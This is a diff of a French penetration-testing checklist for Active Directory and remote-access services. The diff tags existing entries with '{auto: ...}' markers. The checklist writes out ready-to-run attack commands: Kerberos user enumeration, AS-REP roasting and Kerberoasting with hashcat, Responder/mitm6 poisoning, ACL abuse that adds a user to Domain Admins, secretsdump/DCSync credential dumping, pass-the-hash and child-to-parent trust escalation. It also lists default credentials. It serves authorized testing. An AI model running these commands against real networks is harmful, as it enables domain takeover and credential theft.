@@ -105,7 +105,7 @@ Une case par test. Quand toutes les cases d'une phase sont cochées, la machine 
 ### Accès distants {ports: 23,3389,5900,5985,5986}
 
 - [ ] RDP :: nxc rdp $IP -u user -p pass ; nmap -p3389 --script rdp-enum-encryption $IP (BlueKeep : voir section 3)
-- [ ] WinRM :: nxc winrm $IP -u user -p pass ; evil-winrm -i $IP -u user -p pass
+- [ ] WinRM :: nxc winrm $IP -u user -p pass ; evil-winrm -i $IP -u user -p pass {auto: nxc-auth,evil-winrm}
 - [ ] VNC :: nmap -p5900 --script vnc-info $IP ; vncviewer $IP (sans mot de passe ?)
 - [ ] Telnet :: nc -nv $IP 23 puis creds par défaut (admin:admin, root:root, cisco:cisco)
 
@@ -201,8 +201,8 @@ Variables : export DC=10.10.10.10 DOMAIN=corp.local. Mots de passe et noms à ad
 
 - [ ] Heure synchronisée et FQDN du DC connu :: sudo ntpdate $DC ; echo "$DC dc01.$DOMAIN $DOMAIN" | sudo tee -a /etc/hosts
 - [ ] Session nulle SMB / LDAP :: nxc smb $DC -u '' -p '' --shares --users --pass-pol ; ldapsearch -x -H ldap://$DC -s base namingcontexts puis ldapsearch -x -H ldap:// $DC -b "DN" "(objectClass=user)" sAMAccountName
-- [ ] Utilisateurs Kerberos :: kerbrute userenum -d $DOMAIN --dc $DC $WL/Usernames/xato-net-10-million-usernames.txt
-- [ ] AS-REP roasting :: impacket-GetNPUsers $DOMAIN/ -usersfile users.txt -no-pass -dc-ip $DC -format hashcat -outputfile asrep.txt puis hashcat -m 18200 asrep.txt rockyou.txt
+- [ ] Utilisateurs Kerberos :: kerbrute userenum -d $DOMAIN --dc $DC $WL/Usernames/xato-net-10-million-usernames.txt {auto: kerbrute-users}
+- [ ] AS-REP roasting :: impacket-GetNPUsers $DOMAIN/ -usersfile users.txt -no-pass -dc-ip $DC -format hashcat -outputfile asrep.txt puis hashcat -m 18200 asrep.txt rockyou.txt {auto: asrep-roast}
 - [ ] Responder et mitm6 :: sudo responder -I eth0 -dwv ; sudo mitm6 -d $DOMAIN ; hashs : hashcat -m 5600 netntlmv2.txt rockyou.txt
 - [ ] Signature SMB / LDAP :: nxc smb 10.10.10.0/24 --gen-relay-list relay.txt ; nxc ldap $DC -u user -p pass -M ldap-checker
 - [ ] Politique de verrouillage lue avant tout spray :: nxc smb $DC -u '' -p '' --pass-pol ou rpcclient -U "" -N $DC -c getdompwinfo (noter le seuil et la fenêtre)
@@ -212,11 +212,11 @@ Variables : export DC=10.10.10.10 DOMAIN=corp.local. Mots de passe et noms à ad
 ### Avec un compte valide
 
 - [ ] Énumération complète :: nxc smb $DC -u user -p pass --shares --users --groups ; nxc ldap $DC -u user -p pass -M get-desc-users
-- [ ] Kerberoasting :: impacket-GetUserSPNs $DOMAIN/user:pass -dc-ip $DC -request -outputfile kerb.txt puis hashcat -m 13100 kerb.txt rockyou.txt
-- [ ] Collecte BloodHound CE :: bloodhound-ce-python -u user -p pass -d $DOMAIN -ns $DC -c All --zip ; importer le zip, marquer les comptes possédés "owned"
+- [ ] Kerberoasting :: impacket-GetUserSPNs $DOMAIN/user:pass -dc-ip $DC -request -outputfile kerb.txt puis hashcat -m 13100 kerb.txt rockyou.txt {auto: kerberoast}
+- [ ] Collecte BloodHound CE :: bloodhound-ce-python -u user -p pass -d $DOMAIN -ns $DC -c All --zip ; importer le zip, marquer les comptes possédés "owned" {auto: bloodhound}
 - [ ] Chemins vers Domain Admins :: dans BloodHound CE, requêtes prédéfinies "Shortest Paths to Domain Admins", "Kerberoastable", "DCSync rights", puis clic droit sur le compte owned
 - [ ] ACL abusables :: bloodyAD --host $DC -d $DOMAIN -u user -p pass set password CIBLE 'Nouveau123!' ; bloodyAD --host $DC -d $DOMAIN -u user -p pass add groupMember 'Domain Admins' user ; certipy shadow auto -u user@$DOMAIN -p pass -account CIBLE -dc-ip $DC
-- [ ] ADCS :: certipy find -u user@$DOMAIN -p pass -dc-ip $DC -vulnerable -stdout (ESC1 à ESC8)
+- [ ] ADCS :: certipy find -u user@$DOMAIN -p pass -dc-ip $DC -vulnerable -stdout (ESC1 à ESC8) {auto: certipy-find}
 - [ ] MachineAccountQuota et délégation :: nxc ldap $DC -u user -p pass -M maq ; impacket-findDelegation $DOMAIN/user:pass -dc-ip $DC
 - [ ] LAPS, gMSA, descriptions :: nxc ldap $DC -u user -p pass -M laps ; nxc ldap $DC -u user -p pass --gmsa ; -M get-desc-users
 - [ ] Droits sur les partages :: nxc smb $DC -u user -p pass --shares (comparer avec la session nulle)
@@ -225,7 +225,7 @@ Variables : export DC=10.10.10.10 DOMAIN=corp.local. Mots de passe et noms à ad
 
 ### Après des droits élevés
 
-- [ ] Dump des secrets :: nxc smb $DC -u admin -p pass --sam --lsa --ntds ; impacket-secretsdump $DOMAIN/admin:pass@$DC
+- [ ] Dump des secrets :: nxc smb $DC -u admin -p pass --sam --lsa --ntds ; impacket-secretsdump $DOMAIN/admin:pass@$DC {auto: secretsdump}
 - [ ] DCSync et hash krbtgt :: impacket-secretsdump $DOMAIN/admin:pass@$DC -just-dc-user krbtgt
 - [ ] Pass-the-Hash et Pass-the-Ticket :: nxc smb 10.10.10.0/24 -u administrator -H NTLM --local-auth ; impacket-getTGT $DOMAIN/user -hashes :NTLM puis export KRB5CCNAME=user.ccache
 - [ ] Trusts :: nxc ldap $DC -u user -p pass -M enum_trusts ; enfant vers parent : impacket-raiseChild -target-exec PARENT_DC $CHILD/admin ou impacket-ticketer ... -extra-sid SID_PARENT-519 hacker
